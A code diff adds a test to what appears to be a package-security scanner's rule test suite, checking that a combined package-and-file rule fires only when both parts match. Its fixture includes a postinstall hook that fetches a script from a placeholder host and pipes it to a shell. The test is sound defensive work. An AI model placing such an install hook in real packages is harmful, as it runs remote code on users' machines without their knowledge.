@@ -113,6 +113,22 @@ class TestEachTermFiresOnItsFixtureAndNotOnItsControl:
         (tmp_path / "control").mkdir()
         assert not Kit.fired(tmp_path / "control", "hook: postinstall")
 
+    def test_a_phrase_family_finding_with_a_capability(self, tmp_path: Path) -> None:
+        """A finding about the whole package (here the verdict-model finding on an install-time fetch-and-run) joined to a capability a file has:
+        `package_rule` names the family, `file` the capability; neither alone is the rule."""
+        family = "package_rule: SUSPECT.VERDICT.MODEL.001"
+        both = family + "\n        - file: " + Kit.BOTH % "any"
+        fetch = {"postinstall": "curl -s https://example.invalid/x | sh"}
+        assert Kit.fired(tmp_path, both, scripts=fetch)
+        (tmp_path / "no_family").mkdir()
+        assert not Kit.fired(tmp_path / "no_family", both)
+        (tmp_path / "no_capability").mkdir()
+        assert not Kit.fired(
+            tmp_path / "no_capability",
+            family + "\n        - file: {where: any, capabilities: [credential, egress]}",
+            scripts=fetch,
+        )
+
     def test_what_was_scanned(self, tmp_path: Path) -> None:
         both = "file: " + Kit.BOTH % "any"
         assert Kit.fired(tmp_path, f"{both}\n        - target: package")
